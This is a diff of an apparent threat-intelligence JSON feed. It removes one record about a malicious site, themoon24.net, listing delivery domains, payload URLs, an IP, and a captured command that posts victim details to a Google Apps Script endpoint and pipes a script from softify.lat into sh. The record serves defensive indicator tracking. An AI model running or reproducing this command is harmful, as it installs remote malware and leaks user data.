@@ -10433,29 +10433,5 @@
     ],
     "ReportId": "cmxdngyw601ew0omlyaz4nji4",
     "ScannedAt": "2026-12-07T19:15:10.174000+00:00"
-  },
-  {
-    "UrlDomain": "themoon24.net",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "script.google.com",
-      "softify.lat"
-    ],
-    "PayloadUrl": [
-      "https://softify.lat/u/8ecec3ba",
-      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
-      "https://softify.lat/w/8ecec3ba"
-    ],
-    "IP": [
-      "172.67.168.160"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=031f8c4a-2643-4b7e-bcb9-875f4a868383&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fthemoon24[.]net%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T18%3A08%3A17.593Z&lastShellAt=2026-12-07T18%3A08%3A17.593Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
-      "https://softify.lat/u/8ecec3ba"
-    ],
-    "ReportId": "cmxdl3yjz01do0omlmco09q7s",
-    "ScannedAt": "2026-12-07T18:09:03.894000+00:00"
   }
 ]
